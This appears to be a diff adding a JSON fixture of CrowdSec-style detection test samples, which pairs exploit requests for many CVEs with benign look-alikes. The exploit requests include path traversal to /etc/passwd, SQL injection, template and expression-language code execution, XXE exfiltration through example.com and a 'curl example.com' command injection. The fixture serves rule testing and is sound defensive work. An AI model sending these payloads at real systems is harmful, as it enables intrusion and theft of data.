@@ -1,0 +1,1405 @@
+{
+ "CVE-2026-97229": {
+  "source": "CrowdSec Hub test sample",
+  "attack": [
+   {
+    "method": "POST",
+    "target": "/api/v4/ci/lint",
+    "headers": {
+     "Content-Type": "application/json",
+     "Accept": "application/json"
+    },
+    "body": "{\"content\":\"stages:\\n  - scan\\ncve_97229_probe:\\n  stage: scan\\n  rules:\\n    - exists:\\n        regexp: \\\"{5(?#)7805}\\\"\\n  script:\\n    - echo 1\\n\"}"
+   }
+  ],
+  "normal": [
+   {
+    "method": "POST",
+    "target": "/api/v4/ci/lint",
+    "headers": {
+     "Content-Type": "application/json"
+    },
+    "body": "{\"content\":\"test:\\n  script:\\n    - echo ${CI_COMMIT_SHA} (#1)\\n\"}"
+   }
+  ]
+ },
+ "CVE-2026-21589": {
+  "source": "CrowdSec Hub test sample",
+  "attack": [
+   {
+    "method": "GET",
+    "target": "/download/resources/jira.webresources:color-picker-popup/images/..::..::..::..::..::WEB-INF::web.xml",
+    "headers": {},
+    "body": null
+   }
+  ],
+  "normal": [
+   {
+    "method": "GET",
+    "target": "/download/resources/jira.webresources:color-picker-popup/images/picker.png",
+    "headers": {},
+    "body": null
+   }
+  ]
+ },
+ "CVE-2026-85706": {
+  "source": "CrowdSec Hub test sample",
+  "attack": [
+   {
+    "method": "POST",
+    "target": "/api/v4/projects/1/repository/%66iles/probe?file=&file.path=/cve-2026-85706-probe&file.size=1&Content-Type=application/x-www-form-urlencoded",
+    "headers": {
+     "Content-Type": "application/x-www-form-urlencoded",
+     "Accept": "application/json, */*"
+    },
+    "body": null
+   },
+   {
+    "method": "POST",
+    "target": "/api/v4/projects/1/repository/commits/",
+    "headers": {
+     "Content-Type": "application/x-www-form-urlencoded"
+    },
+    "body": "file=&file.path=/etc/gitlab/gitlab-secrets.json&file.size=1"
+   }
+  ],
+  "normal": [
+   {
+    "method": "POST",
+    "target": "/api/v4/projects/1/repository/commits",
+    "headers": {
+     "Content-Type": "application/json"
+    },
+    "body": "{\"branch\":\"main\",\"commit_message\":\"add file.path\",\"actions\":[{\"action\":\"create\",\"file_path\":\"a.txt\",\"content\":\"x\"}]}"
+   },
+   {
+    "method": "GET",
+    "target": "/api/v4/projects/1/repository/files/README.md?ref=main",
+    "headers": {},
+    "body": null
+   }
+  ]
+ },
+ "CVE-2026-72898": {
+  "source": "CrowdSec Hub test sample",
+  "attack": [
+   {
+    "method": "POST",
+    "target": "/api/session/reset_password",
+    "headers": {
+     "Content-Type": "application/json"
+    },
+    "body": "{\"token\":{\"select\":1},\"password\":\"TestPassword1!\"}"
+   },
+   {
+    "method": "POST",
+    "target": "/api/session/reset_password",
+    "headers": {
+     "Content-Type": "application/json"
+    },
+    "body": "{\"token\":{\"select\":[\"email\",\"id\"],\"from\":[\"core_user\"],\"where\":[\"=\",\"is_superuser\",true],\"limit\":1},\"password\":\"TestPassword1!\"}"
+   },
+   {
+    "method": "POST",
+    "target": "/api/session/reset_password",
+    "headers": {
+     "Content-Type": "application/json"
+    },
+    "body": "{\"token\":\"1_0000\",\"password\":\"TestPassword1!\",\"user-id\":{\"select\":[\"id\"],\"from\":[\"core_user\"],\"where\":[\"=\",\"is_superuser\",true],\"limit\":1}}"
+   }
+  ],
+  "normal": [
+   {
+    "method": "POST",
+    "target": "/api/session/reset_password",
+    "headers": {
+     "Content-Type": "application/json"
+    },
+    "body": "{\"token\":\"1_0f3a9b2c-1111-2222-3333-444455556666\",\"password\":\"a [new] {passphrase}\"}"
+   },
+   {
+    "method": "POST",
+    "target": "/api/session/reset_password",
+    "headers": {
+     "Content-Type": "application/json"
+    },
+    "body": "{\"token\":\"1_0000-abcdef\",\"password\":\"TestPassword1!\"}"
+   }
+  ]
+ },
+ "CVE-2026-9082": {
+  "source": "CrowdSec Hub test sample",
+  "attack": [
+   {
+    "method": "GET",
+    "target": "/jsonapi/node/article?filter%5Bf%5D%5Bcondition%5D%5Bpath%5D=title&filter%5Bf%5D%5Bcondition%5D%5Boperator%5D=IN&filter%5Bf%5D%5Bcondition%5D%5Bvalue%5D%5B0%5D=ywh-test&filter%5Bf%5D%5Bcondition%5D%5Bvalue%5D%5B0%7C%7C%28SELECT%20%27ywh-test%27%3A%3Atext%5B%5D%29%5D=y",
+    "headers": {},
+    "body": null
+   },
+   {
+    "method": "GET",
+    "target": "/jsonapi/node/article?filter%5Bf%5D%5Bcondition%5D%5Bpath%5D=title&filter%5Bf%5D%5Bcondition%5D%5Boperator%5D=IN&filter%5Bf%5D%5Bcondition%5D%5Bvalue%5D%5B0%5D=ywh-test&filter%5Bf%5D%5Bcondition%5D%5Bvalue%5D%5B0%60%28SELECT%20%27ywh-test%27%3A%3Atext%5B%5D%29%60%5D=y",
+    "headers": {},
+    "body": null
+   }
+  ],
+  "normal": [
+   {
+    "method": "GET",
+    "target": "/jsonapi/node/article?filter%5Btitle%5D=a%7C%7Cb&page%5Blimit%5D=10",
+    "headers": {},
+    "body": null
+   }
+  ]
+ },
+ "CVE-2025-8110": {
+  "source": "CrowdSec Hub test sample",
+  "attack": [
+   {
+    "method": "PUT",
+    "target": "/api/v1/repos/testuser/testrepo/contents/../../../../etc/passwd",
+    "headers": {
+     "Authorization": "token randomstring",
+     "Content-Type": "application/json"
+    },
+    "body": "{\n  \"content\": \"dGVzdA==\",\n  \"message\": \"symlink bypass test\"\n}\n"
+   }
+  ],
+  "normal": [
+   {
+    "method": "PUT",
+    "target": "/api/v1/repos/mei/site/contents/docs/readme.md",
+    "headers": {
+     "Content-Type": "application/json"
+    },
+    "body": "{\"content\":\"aGVsbG8=\",\"message\":\"see ../notes\"}"
+   }
+  ]
+ },
+ "CVE-2021-43798": {
+  "source": "CrowdSec Hub test sample",
+  "attack": [
+   {
+    "method": "GET",
+    "target": "/public/plugins/alertlist/../../../windows/win.ini",
+    "headers": {},
+    "body": null
+   }
+  ],
+  "normal": [
+   {
+    "method": "GET",
+    "target": "/public/plugins/alertlist/img/icn-singlestat-panel.svg",
+    "headers": {},
+    "body": null
+   }
+  ]
+ },
+ "CVE-2025-61882": {
+  "source": "minimal request matching the rule",
+  "attack": [
+   {
+    "method": "GET",
+    "target": "/OA_HTML/help/../ieshostedsurvey.jsp",
+    "headers": {},
+    "body": null
+   },
+   {
+    "method": "POST",
+    "target": "/OA_HTML/configurator/UiServlet",
+    "headers": {
+     "Content-Type": "application/x-www-form-urlencoded"
+    },
+    "body": "getUiType=%2FOA_HTML%2Fhelp%2F..%2Fieshostedsurvey.jsp"
+   }
+  ],
+  "normal": [
+   {
+    "method": "GET",
+    "target": "/OA_HTML/help/index.html",
+    "headers": {},
+    "body": null
+   },
+   {
+    "method": "POST",
+    "target": "/OA_HTML/configurator/UiServlet",
+    "headers": {
+     "Content-Type": "application/x-www-form-urlencoded"
+    },
+    "body": "getUiType=runtime&redirectFromJsp=1"
+   }
+  ]
+ },
+ "CVE-2025-47812": {
+  "source": "CrowdSec Hub test sample",
+  "attack": [
+   {
+    "method": "POST",
+    "target": "/loginok.html",
+    "headers": {
+     "Content-Type": "application/x-www-form-urlencoded"
+    },
+    "body": "username=anonymous%00]]%0dlocal+h+%3d+io.popen(\"echo CVE-2025-47812\")%0dlocal+r+%3d+h%3aread(\"*a\")%0dh%3aclose()%0dprint(r)%0d--&password="
+   }
+  ],
+  "normal": [
+   {
+    "method": "POST",
+    "target": "/loginok.html",
+    "headers": {
+     "Content-Type": "application/x-www-form-urlencoded"
+    },
+    "body": "username=mei.tan&password=correct-horse"
+   }
+  ]
+ },
+ "CVE-2025-3248": {
+  "source": "CrowdSec Hub test sample",
+  "attack": [
+   {
+    "method": "POST",
+    "target": "/api/v1/validate/code",
+    "headers": {
+     "Content-Type": "application/json"
+    },
+    "body": "{\"code\": \"@exec('raise Exception(__import__(\\\"subprocess\\\").check_output([\\\"cat\\\", \\\"/etc/passwd\\\"]))')\\ndef foo():\\n  pass\"}"
+   }
+  ],
+  "normal": [
+   {
+    "method": "POST",
+    "target": "/api/v1/validate/code",
+    "headers": {
+     "Content-Type": "application/json"
+    },
+    "body": "{\"code\":\"def add(a, b):\\n    return a + b\"}"
+   }
+  ]
+ },
+ "CVE-2024-57727": {
+  "source": "CrowdSec Hub test sample",
+  "attack": [
+   {
+    "method": "GET",
+    "target": "/toolbox-resource/../serverconfig.xml",
+    "headers": {},
+    "body": null
+   }
+  ],
+  "normal": [
+   {
+    "method": "GET",
+    "target": "/toolbox-resource/css/site.css",
+    "headers": {},
+    "body": null
+   }
+  ]
+ },
+ "CVE-2021-26086": {
+  "source": "CrowdSec Hub test sample",
+  "attack": [
+   {
+    "method": "GET",
+    "target": "/s/inert/_/%3b/WEB-INF/web.xml",
+    "headers": {},
+    "body": null
+   },
+   {
+    "method": "GET",
+    "target": "/s/inert/_/;/WEB-INF/classes/seraph-config.xml",
+    "headers": {},
+    "body": null
+   },
+   {
+    "method": "GET",
+    "target": "/s/inert/_/%3b/WEB-INF/decorators.xml",
+    "headers": {},
+    "body": null
+   },
+   {
+    "method": "GET",
+    "target": "/s/inert/_/%3b/META-INF/maven/com.atlassian.jira/jira-webapp-dist/pom.properties",
+    "headers": {},
+    "body": null
+   },
+   {
+    "method": "GET",
+    "target": "/s/inert/_/%3b/META-INF/maven/com.atlassian.jira/jira-webapp-dist/pom.xml",
+    "headers": {},
+    "body": null
+   },
+   {
+    "method": "GET",
+    "target": "/s/inert/_/%3b/META-INF/maven/com.atlassian.jira/atlassian-jira-webapp/pom.xml",
+    "headers": {},
+    "body": null
+   },
+   {
+    "method": "GET",
+    "target": "/s/inert/_/%3b/META-INF/maven/com.atlassian.jira/atlassian-jira-webapp/pom.properties",
+    "headers": {},
+    "body": null
+   }
+  ],
+  "normal": [
+   {
+    "method": "GET",
+    "target": "/s/abc123/_/download/batch/styles.css",
+    "headers": {},
+    "body": null
+   },
+   {
+    "method": "GET",
+    "target": "/wiki/web-inf-explained",
+    "headers": {},
+    "body": null
+   }
+  ]
+ },
+ "CVE-2024-51567": {
+  "source": "CrowdSec Hub test sample",
+  "attack": [
+   {
+    "method": "PUT",
+    "target": "/dataBases/upgrademysqlstatus",
+    "headers": {
+     "Content-Type": "application/json"
+    },
+    "body": "{\n  \"statusFile\": \"/dev/null; whoami > /tmp/id; #\"\n}"
+   }
+  ],
+  "normal": [
+   {
+    "method": "PUT",
+    "target": "/dataBases/upgrademysqlstatus",
+    "headers": {
+     "Content-Type": "application/json"
+    },
+    "body": "{\"statusFile\":\"/home/cyberpanel/upgrade.log\"}"
+   }
+  ]
+ },
+ "CVE-2024-27348": {
+  "source": "CrowdSec Hub test sample",
+  "attack": [
+   {
+    "method": "POST",
+    "target": "/gremlin",
+    "headers": {
+     "Content-Type": "application/json"
+    },
+    "body": "{\"gremlin\": \"Thread thread = Thread.currentThread();Class clz = Class.forName(\\\"java.lang.Thread\\\");java.lang.reflect.Field field = clz.getDeclaredField(\\\"name\\\");field.setAccessible(true);field.set(thread, \\\"SL7\\\");Class processBuilderClass = Class.forName(\\\"java.lang.ProcessBuilder\\\");java.lang.reflect.Constructor constructor = processBuilderClass.getConstructor(java.util.List.class);java.util.List command = java.util.Arrays.asList(\\\"ping\\\", \\\"example.com\\\");Object processBuilderInstance = constructor.newInstance(command);java.lang.reflect.Method startMethod = processBuilderClass.getMethod(\\\"start\\\");startMethod.invoke(processBuilderInstance);\", \"bindings\": {}, \"language\": \"gremlin-groovy\", \"aliases\": {}}"
+   }
+  ],
+  "normal": [
+   {
+    "method": "POST",
+    "target": "/gremlin",
+    "headers": {
+     "Content-Type": "application/json"
+    },
+    "body": "{\"gremlin\":\"g.V().limit(10)\"}"
+   }
+  ]
+ },
+ "CVE-2024-23897": {
+  "source": "minimal request matching the rule",
+  "attack": [
+   {
+    "method": "POST",
+    "target": "/cli?remoting=false",
+    "headers": {
+     "Side": "upload",
+     "Content-Type": "application/octet-stream"
+    },
+    "body": "help @/etc/hostname"
+   }
+  ],
+  "normal": [
+   {
+    "method": "POST",
+    "target": "/cli?remoting=false",
+    "headers": {
+     "Side": "download",
+     "Content-Type": "application/octet-stream"
+    },
+    "body": "who-am-i"
+   },
+   {
+    "method": "POST",
+    "target": "/cli?remoting=false",
+    "headers": {
+     "Side": "upload",
+     "Content-Type": "application/octet-stream"
+    },
+    "body": "build my-job -p BRANCH=main"
+   }
+  ]
+ },
+ "CVE-2024-32113": {
+  "source": "CrowdSec Hub test sample",
+  "attack": [
+   {
+    "method": "POST",
+    "target": "/webtools/control/forgotPassword;/ProgramExport",
+    "headers": {
+     "Content-Type": "application/x-www-form-urlencoded"
+    },
+    "body": "groovyProgram=throw+new+Exception('id'.execute().text);"
+   },
+   {
+    "method": "POST",
+    "target": "/webtools/control/forgotPassword;/ProgramExport",
+    "headers": {
+     "Content-Type": "application/x-www-form-urlencoded"
+    },
+    "body": "groovyProgram=\\u0074\\u0068\\u0072\\u006f\\u0077\\u0020\\u006e\\u0065\\u0077\\u0020\\u0045\\u0078\\u0063\\u0065\\u0070\\u0074\\u0069\\u006f\\u006e\\u0028\\u0027\\u0069\\u0064\\u0027\\u002e\\u0065\\u0078\\u0065\\u0063\\u0075\\u0074\\u0065\\u0028\\u0029\\u002e\\u0074\\u0065\\u0078\\u0074\\u0029\\u003b"
+   }
+  ],
+  "normal": [
+   {
+    "method": "POST",
+    "target": "/webtools/control/forgotPassword",
+    "headers": {
+     "Content-Type": "application/x-www-form-urlencoded"
+    },
+    "body": "USERNAME=admin"
+   }
+  ]
+ },
+ "CVE-2024-34102": {
+  "source": "CrowdSec Hub test sample",
+  "attack": [
+   {
+    "method": "POST",
+    "target": "/rest/V1/guest-carts/1/estimate-shipping-methods/2",
+    "headers": {
+     "Content-Type": "application/json"
+    },
+    "body": "{\"address\":{\"totalsCollector\":{\"collectorList\":{\"totalCollector\":{\"sourceData\":{\"data\":\"<?xml version='1.0' ?> <!DOCTYPE r [ <!ELEMENT r ANY > <!ENTITY % sp SYSTEM 'http://example.com'> %sp; %param1; ]> <r>&exfil;</r>\",\"options\": 16}}}}}}"
+   },
+   {
+    "method": "POST",
+    "target": "/rest/V1/guest-carts/1/estimate-shipping-methods/3",
+    "headers": {
+     "Content-Type": "application/json"
+    },
+    "body": "{\"address\":{\"totalsCollector\":{\"collectorList\":{\"totalCollector\":{\"sourceData\":{\"data\":\"http://example.com/xxe.xml\",\"dataIsURL\":true,\"options\":12345678}}}}}}      "
+   }
+  ],
+  "normal": [
+   {
+    "method": "POST",
+    "target": "/rest/V1/guest-carts/1/estimate-shipping-methods",
+    "headers": {
+     "Content-Type": "application/json"
+    },
+    "body": "{\"address\":{\"country_id\":\"SG\",\"postcode\":\"018956\",\"street\":[\"1 Example Road\"]}}"
+   }
+  ]
+ },
+ "CVE-2024-4577": {
+  "source": "CrowdSec Hub test sample",
+  "attack": [
+   {
+    "method": "POST",
+    "target": "/php-cgi/php-cgi.exe?%ADd+cgi.force_redirect%3d0+%ADd+cgi.redirect_status_env+%ADd+allow_url_include%3d1+%ADd+auto_prepend_file%3dphp://input",
+    "headers": {},
+    "body": null
+   },
+   {
+    "method": "POST",
+    "target": "/index.php?%ADd+cgi.force_redirect%3d0+%ADd+cgi.redirect_status_env+%ADd+allow_url_include%3d1+%ADd+auto_prepend_file%3dphp://input",
+    "headers": {},
+    "body": null
+   },
+   {
+    "method": "POST",
+    "target": "/test.php?%ADd+cgi.force_redirect%3d0+%ADd+cgi.redirect_status_env+%ADd+allow_url_include%3d1+%ADd+auto_prepend_file%3dphp://input",
+    "headers": {},
+    "body": null
+   },
+   {
+    "method": "POST",
+    "target": "/test.hello?%ADd+cgi.force_redirect%3d0+%ADd+cgi.redirect_status_env+%ADd+allow_url_include%3d1+%ADd+auto_prepend_file%3dphp://input",
+    "headers": {},
+    "body": null
+   }
+  ],
+  "normal": [
+   {
+    "method": "GET",
+    "target": "/index.php?page=2&sort=%ADname",
+    "headers": {},
+    "body": null
+   },
+   {
+    "method": "GET",
+    "target": "/search.php?q=%C2%AD",
+    "headers": {},
+    "body": null
+   },
+   {
+    "method": "POST",
+    "target": "/foo.php",
+    "headers": {},
+    "body": null
+   }
+  ]
+ },
+ "CVE-2024-27198": {
+  "source": "CrowdSec Hub test sample",
+  "attack": [
+   {
+    "method": "GET",
+    "target": "/hax?jsp=/app/rest/server;.jsp",
+    "headers": {},
+    "body": null
+   }
+  ],
+  "normal": [
+   {
+    "method": "GET",
+    "target": "/app/rest/server",
+    "headers": {},
+    "body": null
+   },
+   {
+    "method": "GET",
+    "target": "/login.html;jsessionid=abc.jsp",
+    "headers": {},
+    "body": null
+   }
+  ]
+ },
+ "CVE-2023-22527": {
+  "source": "CrowdSec Hub test sample",
+  "attack": [
+   {
+    "method": "POST",
+    "target": "/template/aui/text-inline.vm",
+    "headers": {
+     "Content-Type": "application/x-www-form-urlencoded"
+    },
+    "body": "label=aaa\\u0027%2b#request.get(\\u0027.KEY_velocity.struts2.context\\u0027).internalGet(\\u0027ognl\\u0027).findValue(#parameters.poc[0],{})%2b\\u0027&poc=@org.apache.struts2.ServletActionContext@getResponse().setHeader(\\u0027x_vuln_check\\u0027,(new+freemarker.template.utility.Execute()).exec({\"whoami\"}))"
+   }
+  ],
+  "normal": [
+   {
+    "method": "POST",
+    "target": "/template/aui/text-inline.vm",
+    "headers": {
+     "Content-Type": "application/x-www-form-urlencoded"
+    },
+    "body": "label=Project+name&id=name"
+   }
+  ]
+ },
+ "CVE-2023-22515": {
+  "source": "CrowdSec Hub test sample",
+  "attack": [
+   {
+    "method": "POST",
+    "target": "/setup/setupadministrator.action",
+    "headers": {
+     "Content-Type": "application/x-www-form-urlencoded",
+     "X-Atlassian-Token": "no-check"
+    },
+    "body": "username=inert&fullName=admin&email=inert.com&password=inert&confirm=inert&setup-next-button=Next"
+   }
+  ],
+  "normal": [
+   {
+    "method": "POST",
+    "target": "/setup/setupadministrator.action",
+    "headers": {
+     "Content-Type": "application/x-www-form-urlencoded"
+    },
+    "body": "username=admin&fullName=Admin&password=x&confirm=x"
+   },
+   {
+    "method": "GET",
+    "target": "/setup/setupadministrator.action",
+    "headers": {},
+    "body": null
+   }
+  ]
+ },
+ "CVE-2023-42793": {
+  "source": "CrowdSec Hub test sample",
+  "attack": [
+   {
+    "method": "POST",
+    "target": "/app/rest/users/id:1/tokens/RPC2",
+    "headers": {},
+    "body": null
+   }
+  ],
+  "normal": [
+   {
+    "method": "GET",
+    "target": "/app/rest/users/id:1/tokens",
+    "headers": {},
+    "body": null
+   },
+   {
+    "method": "GET",
+    "target": "/app/rest/builds?locator=count:10",
+    "headers": {},
+    "body": null
+   }
+  ]
+ },
+ "CVE-2021-3129": {
+  "source": "CrowdSec Hub test sample",
+  "attack": [
+   {
+    "method": "POST",
+    "target": "/_ignition/execute-solution",
+    "headers": {
+     "Accept": "application/json",
+     "Content-Type": "application/json"
+    },
+    "body": "{\"solution\": \"Facade\\\\Ignition\\\\Solutions\\\\MakeViewVariableOptionalSolution\", \"parameters\": {\"variableName\": \"cve20213129\", \"viewFile\": \"php://filter/write=convert.quoted-printable-decode|convert.iconv.utf-16le.utf-8|convert.base64-decode/resource=../storage/logs/laravel.log\"}}"
+   },
+   {
+    "method": "POST",
+    "target": "/_ignition/execute-solution",
+    "headers": {
+     "Accept": "application/json",
+     "Content-Type": "application/json"
+    },
+    "body": "{\"solution\": \"Facade\\\\Ignition\\\\Solutions\\\\MakeViewVariableOptionalSolution\", \"parameters\": {\"variableName\": \"cve20213129\", \"viewFile\": \"phar://../storage/logs/laravel.log/test.txt\"}}"
+   }
+  ],
+  "normal": [
+   {
+    "method": "POST",
+    "target": "/_ignition/execute-solution",
+    "headers": {
+     "Content-Type": "application/json"
+    },
+    "body": "{\"solution\":\"MakeViewVariableOptionalSolution\",\"parameters\":{\"variableName\":\"user\",\"viewFile\":\"/var/www/resources/views/welcome.blade.php\"}}"
+   }
+  ]
+ },
+ "CVE-2023-38205": {
+  "source": "CrowdSec Hub test sample",
+  "attack": [
+   {
+    "method": "GET",
+    "target": "/hax/..CFIDE/wizards/common/utils.cfc?method=wizardHash&inPassword=foo&_cfclient=true&returnFormat=wddx",
+    "headers": {},
+    "body": null
+   }
+  ],
+  "normal": [
+   {
+    "method": "GET",
+    "target": "/CFIDE/wizards/common/utils.cfc",
+    "headers": {},
+    "body": null
+   }
+  ]
+ },
+ "CVE-2022-35914": {
+  "source": "CrowdSec Hub test sample",
+  "attack": [
+   {
+    "method": "POST",
+    "target": "/vendor/htmlawed/htmlawed/htmLawedTest.php",
+    "headers": {
+     "Content-Type": "application/x-www-form-urlencoded",
+     "Cookie": "sid=foo"
+    },
+    "body": "sid=foo&hhook=exec&text=inert"
+   }
+  ],
+  "normal": [
+   {
+    "method": "GET",
+    "target": "/vendor/htmlawed/htmlawed/README.txt",
+    "headers": {},
+    "body": null
+   }
+  ]
+ },
+ "CVE-2022-46169": {
+  "source": "CrowdSec Hub test sample",
+  "attack": [
+   {
+    "method": "GET",
+    "target": "/remote_agent.php?action=polldata&local_data_ids[0]=1&host_id=1&poller_id=%3Bcurl%20example.com%20-H%20'User-Agent%3a%20inert'%3B",
+    "headers": {
+     "X-Forwarded-For": "127.0.0.1"
+    },
+    "body": null
+   }
+  ],
+  "normal": [
+   {
+    "method": "GET",
+    "target": "/remote_agent.php?action=polldata&local_data_ids[0]=6&host_id=1&poller_id=1",
+    "headers": {},
+    "body": null
+   }
+  ]
+ },
+ "CVE-2022-26134": {
+  "source": "CrowdSec Hub test sample",
+  "attack": [
+   {
+    "method": "GET",
+    "target": "/%24%7B%28%23a%3D%40org.apache.commons.io.IOUtils%40toString%28%40java.lang.Runtime%40getRuntime%28%29.exec%28%22whoami%22%29.getInputStream%28%29%2C%22utf-8%22%29%29.%28%40com.opensymphony.webwork.ServletActionContext%40getResponse%28%29.setHeader%28%22X-Cmd-Response%22%2C%23a%29%29%7D/",
+    "headers": {},
+    "body": null
+   }
+  ],
+  "normal": [
+   {
+    "method": "GET",
+    "target": "/display/DOC/Pricing+in+%24+and+%7Bbraces%7D",
+    "headers": {},
+    "body": null
+   },
+   {
+    "method": "GET",
+    "target": "/%24%7Bversion%7D/readme",
+    "headers": {},
+    "body": null
+   }
+  ]
+ },
+ "CVE-2022-22954": {
+  "source": "CrowdSec Hub test sample",
+  "attack": [
+   {
+    "method": "GET",
+    "target": "/catalog-portal/ui/oauth/verify?error=&deviceUdid=%24%7b%22%66%72%65%65%6d%61%72%6b%65%72%2e%74%65%6d%70%6c%61%74%65%2e%75%74%69%6c%69%74%79%2e%45%78%65%63%75%74%65%22%3f%6e%65%77%28%29%28%22%63%61%74%20%2f%65%74%63%2f%68%6f%73%74%73%22%29%7d",
+    "headers": {},
+    "body": null
+   }
+  ],
+  "normal": [
+   {
+    "method": "GET",
+    "target": "/catalog-portal/ui/oauth/verify?error=&deviceUdid=8f2a1c44-7d31-4b0e-9c55-0a1b2c3d4e5f",
+    "headers": {},
+    "body": null
+   }
+  ]
+ },
+ "CVE-2022-24086": {
+  "source": "CrowdSec Hub test sample",
+  "attack": [
+   {
+    "method": "POST",
+    "target": "/rest/default/V1/guest-carts/12345/shipping-information",
+    "headers": {
+     "Content-Type": "application/json"
+    },
+    "body": "{\"addressInformation\":{\"shipping_address\":{\"countryId\":\"FR\",\"regionCode\":\"\",\"region\":\"\",\"street\":[\"abcde\"],\"company\":\"\",\"telephone\":\"12345\",\"postcode\":\"12311\",\"city\":\"abcde\",\"firstname\":\"{{var this.getTemplateFilter().filter(foobar)}}{{var this.getTemplateFilter().addAfterFilterCallback(system).filter(cat$IFS/etc/passwd)}}\",\"lastname\":\"abcde\"},\"billing_address\":{\"countryId\":\"FR\",\"regionCode\":\"\",\"region\":\"\",\"street\":[\"abcde\"],\"company\":\"\",\"telephone\":\"12345\",\"postcode\":\"12311\",\"city\":\"abcde\",\"firstname\":\"{{var this.getTemplateFilter().filter(foobar)}}{{var this.getTemplateFilter().addAfterFilterCallback(system).filter(cat$IFS/etc/passwd)}}\",\"lastname\":\"abcde\",\"saveInAddressBook\":null},\"shipping_method_code\":\"flatrate\",\"shipping_carrier_code\":\"flatrate\",\"extension_attributes\":{}}}"
+   }
+  ],
+  "normal": [
+   {
+    "method": "POST",
+    "target": "/rest/default/V1/guest-carts/abc/shipping-information",
+    "headers": {
+     "Content-Type": "application/json"
+    },
+    "body": "{\"addressInformation\":{\"shipping_address\":{\"firstname\":\"Mei\",\"lastname\":\"Tan\",\"city\":\"Singapore\"}}}"
+   }
+  ]
+ },
+ "CVE-2017-9841": {
+  "source": "CrowdSec Hub test sample",
+  "attack": [
+   {
+    "method": "GET",
+    "target": "/vendor/phpunit/phpunit/src/Util/PHP/eval-stdin.php",
+    "headers": {
+     "Content-Type": "text/html"
+    },
+    "body": "<?php echo md5(phpunit_rce);?>"
+   }
+  ],
+  "normal": [
+   {
+    "method": "GET",
+    "target": "/docs/eval-stdin.php-explained",
+    "headers": {},
+    "body": null
+   }
+  ]
+ },
+ "CVE-2020-11738": {
+  "source": "CrowdSec Hub test sample",
+  "attack": [
+   {
+    "method": "GET",
+    "target": "/wp-admin/admin-ajax.php?action=duplicator_download&file=..%2F..%2F..%2F..%2F..%2Fetc%2Fpasswd",
+    "headers": {},
+    "body": null
+   }
+  ],
+  "normal": [
+   {
+    "method": "GET",
+    "target": "/wp-admin/admin-ajax.php?action=duplicator_download&file=site_backup.2026.zip",
+    "headers": {},
+    "body": null
+   },
+   {
+    "method": "GET",
+    "target": "/wp-admin/admin-ajax.php?action=heartbeat&file=..",
+    "headers": {},
+    "body": null
+   }
+  ]
+ },
+ "CVE-2026-26980": {
+  "source": "CrowdSec Hub test sample",
+  "attack": [
+   {
+    "method": "GET",
+    "target": "/ghost/api/content/tags/?key=0123456789abcdef01234567&filter=slug:%5B%27%7C%7CCASE%20WHEN%201%3D1%20THEN%200%20ELSE%20EXP%28710%29%20END%7C%7C%27,test%5D",
+    "headers": {},
+    "body": null
+   },
+   {
+    "method": "GET",
+    "target": "/ghost/api/content/tags/?key=0123456789abcdef01234567&filter=slug:%5B%27%26%26CASE%20WHEN%201%3D1%20THEN%200%20ELSE%20EXP%28710%29%20END%26%26%27,test%5D",
+    "headers": {},
+    "body": null
+   }
+  ],
+  "normal": [
+   {
+    "method": "GET",
+    "target": "/ghost/api/content/posts/?key=0123456789abcdef01234567&filter=tag:news%2Bfeatured:true",
+    "headers": {},
+    "body": null
+   }
+  ]
+ },
+ "CVE-2026-26217": {
+  "source": "CrowdSec Hub test sample",
+  "attack": [
+   {
+    "method": "POST",
+    "target": "/execute_js",
+    "headers": {
+     "Content-Type": "application/json"
+    },
+    "body": "{\"url\": \"file:///etc/passwd\", \"scripts\": [\"document.body.innerText\"]}"
+   }
+  ],
+  "normal": [
+   {
+    "method": "POST",
+    "target": "/execute_js",
+    "headers": {
+     "Content-Type": "application/json"
+    },
+    "body": "{\"url\":\"https://example.com/\",\"scripts\":[\"document.title\"]}"
+   }
+  ]
+ },
+ "CVE-2026-23734": {
+  "source": "CrowdSec Hub test sample",
+  "attack": [
+   {
+    "method": "GET",
+    "target": "/bin/ssx/Main/WebHome?resource=/../../WEB-INF/xwiki.cfg&minify=false",
+    "headers": {},
+    "body": null
+   }
+  ],
+  "normal": [
+   {
+    "method": "GET",
+    "target": "/bin/ssx/Main/WebHome?resource=css%2Fstyle.css&minify=false",
+    "headers": {},
+    "body": null
+   }
+  ]
+ },
+ "CVE-2026-1557": {
+  "source": "CrowdSec Hub test sample",
+  "attack": [
+   {
+    "method": "GET",
+    "target": "/wp-content/plugins/wp-responsive-images/image_handler.php?src=../../../../../../etc/passwd",
+    "headers": {},
+    "body": null
+   }
+  ],
+  "normal": [
+   {
+    "method": "GET",
+    "target": "/wp-content/plugins/wp-responsive-images/image_handler.php?src=2026%2F07%2Fphoto.jpg",
+    "headers": {},
+    "body": null
+   }
+  ]
+ },
+ "CVE-2026-116690": {
+  "source": "CrowdSec Hub test sample",
+  "attack": [
+   {
+    "method": "POST",
+    "target": "/api/2.0/mlflow/model-versions/create",
+    "headers": {
+     "Content-Type": "application/json"
+    },
+    "body": "{\"name\":\"test-model\",\"source\":\"../../../../../../../../etc\",\"tags\":[{\"key\":\"mlflow.prompt.is_prompt\",\"value\":\"true\"}]}"
+   }
+  ],
+  "normal": [
+   {
+    "method": "POST",
+    "target": "/api/2.0/mlflow/model-versions/create",
+    "headers": {
+     "Content-Type": "application/json"
+    },
+    "body": "{\"name\":\"m\",\"source\":\"runs:/0f3a/model\"}"
+   }
+  ]
+ },
+ "CVE-2026-114509": {
+  "source": "CrowdSec Hub test sample",
+  "attack": [
+   {
+    "method": "GET",
+    "target": "/api/user",
+    "headers": {
+     "Content-Type": "application/json",
+     "Accept": "application/json"
+    },
+    "body": "{\"api_token\":[0]}"
+   },
+   {
+    "method": "GET",
+    "target": "/api/me",
+    "headers": {
+     "Content-Type": "application/json",
+     "Accept": "application/json"
+    },
+    "body": "{\"api_token\":[0]}"
+   },
+   {
+    "method": "GET",
+    "target": "/api/profile",
+    "headers": {
+     "Content-Type": "application/json",
+     "Accept": "application/json"
+    },
+    "body": "{\"api_token\":[0]}"
+   },
+   {
+    "method": "GET",
+    "target": "/api/v1/user",
+    "headers": {
+     "Content-Type": "application/json",
+     "Accept": "application/json"
+    },
+    "body": "{\"api_token\":[0]}"
+   }
+  ],
+  "normal": [
+   {
+    "method": "GET",
+    "target": "/api/user",
+    "headers": {
+     "Content-Type": "application/json"
+    },
+    "body": "{\"api_token\":\"8f2a1c447d314b0e\"}"
+   },
+   {
+    "method": "POST",
+    "target": "/api/login",
+    "headers": {
+     "Content-Type": "application/json"
+    },
+    "body": "{\"email\":\"mei@example.com\",\"password\":\"x\"}"
+   },
+   {
